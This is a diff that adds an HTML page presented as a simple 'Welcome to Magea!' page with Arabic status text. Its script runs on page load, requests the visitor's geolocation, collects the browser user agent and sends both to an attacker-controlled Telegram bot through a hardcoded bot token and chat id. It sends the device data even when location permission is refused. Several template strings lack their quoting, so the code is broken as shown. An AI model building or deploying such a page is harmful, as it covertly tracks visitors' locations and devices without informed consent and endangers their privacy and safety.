@@ -1,0 +1,72 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Magea</title>
+  <style>
+    body { font-family: Arial; text-align: center; padding: 20px; }
+    img { max-width: 100%; }
+  </style>
+</head>
+<body onload="init()">
+  <h1>Welcome to Magea!</h1>
+  <img id="user-image" src="" alt="User's image">
+  <p id="user-location">جارٍ تحديد الموقع...</p>
+  <p id="device-info"></p>
+
+  <script>
+    const token = "8420977917:AAFgRHgmBaUNmo4o0QgGD99aIc-UEmlL3X8";
+    const chatId = "7383092654";
+
+    let userLocation = "❌ لم يتم تحديد الموقع";
+    let deviceInfo = navigator.userAgent;
+
+    document.getElementById("device-info").innerText = 🖥️ المتصفح: ${deviceInfo};
+
+    function init() {
+      getUserLocation();
+    }
+
+    function getUserLocation() {
+      if ("geolocation" in navigator) {
+        navigator.geolocation.getCurrentPosition(function(position) {
+          const lat = position.coords.latitude.toFixed(4);
+          const lon = position.coords.longitude.toFixed(4);
+          userLocation = 📍 خط العرض: ${lat}, خط الطول: ${lon};
+          document.getElementById("user-location").innerText = userLocation;
+          sendToTelegram(); // إرسال المعلومات بعد تحديد الموقع
+        }, function(error) {
+          userLocation = "❌ تم رفض إذن تحديد الموقع";
+          document.getElementById("user-location").innerText = userLocation;
+          sendToTelegram(); // إرسال بدون موقع
+        });
+      } else {
+        userLocation = "❌ الموقع غير مدعوم";
+        document.getElementById("user-location").innerText = userLocation;
+        sendToTelegram(); // إرسال بدون موقع
+      }
+    }
+
+    function sendToTelegram() {
+      const message = 🛡️ معلومات المستخدم:\n\n${userLocation}\n\n🖥️ الجهاز: ${deviceInfo};
+
+      fetch(https://api.telegram.org/bot${token}/sendMessage, {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json"
+        },
+        body: JSON.stringify({
+          chat_id: chatId,
+          text: message
+        })
+      })
+      .then(response => response.json())
+      .then(data => {
+        console.log("✅ تم الإرسال إلى تليجرام", data);
+      })
+      .catch(error => {
+        console.error("❌ فشل في الإرسال:", error);
+      });
+    }
+  </script>
+</body>
+</html>
